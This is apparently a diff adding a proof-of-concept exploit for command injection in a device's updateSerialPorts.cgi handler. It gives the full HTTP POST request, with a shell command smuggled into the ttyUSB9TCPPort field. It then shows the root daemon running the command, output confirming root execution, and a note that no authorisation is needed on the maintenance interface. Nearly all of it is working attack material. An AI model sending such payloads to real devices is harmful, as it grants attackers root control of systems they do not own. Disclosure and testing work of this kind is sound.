@@ -1,0 +1,29 @@
+POST /cgi-bin/updateSerialPorts.cgi HTTP/1.1
+Host: <host>
+Authorization: Basic <base64(user:password)>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 200
+
+submit=Apply&ttyUSB9Baud=9600&ttyUSB9Enable=on&ttyUSB9TCPPort=1234%3Bid%3E%2Ftmp%2Fpwn_serial%3Btrue&ttyUSB9FlowControl=on&ttyUSB10Baud=9600&ttyUSB10TCPPort=1000&ttyUSB11Baud=9600&ttyUSB11TCPPort=1000
+
+[Note] ttyUSB9TCPPort decodes to:  1234;id>/tmp/pwn_serial;true
+[Note] No Authorization header is needed on the maintenance Ethernet interface.
+[Note] No reboot is required; the root daemon applies the table on its next cycle.
+
+[Step 2] The handler responds: Successfully updated the port.
+         The stored table /usr/local/sngConfig/system/serialPortForwarding becomes:
+
+ttyUSB9 9600 enabled 1234;id>/tmp/pwn_serial;true enabled
+
+[Step 3] The root daemon then executes:
+
+/sbin/serialPortForwarder -serialPort /dev/ttyUSB9 -serialBaud 9600 -tcpPort 1234;id>/tmp/pwn_serial;true -enableFlowControl
+
+[Step 4] Read the result:
+
+cat /tmp/pwn_serial
+uid=0(root) gid=0(root) groups=0(root)
+
+[Control] A numeric value is accepted without shell interpretation:
+
+submit=Apply&ttyUSB9Baud=9600&ttyUSB9Enable=on&ttyUSB9TCPPort=4000&ttyUSB9FlowControl=on
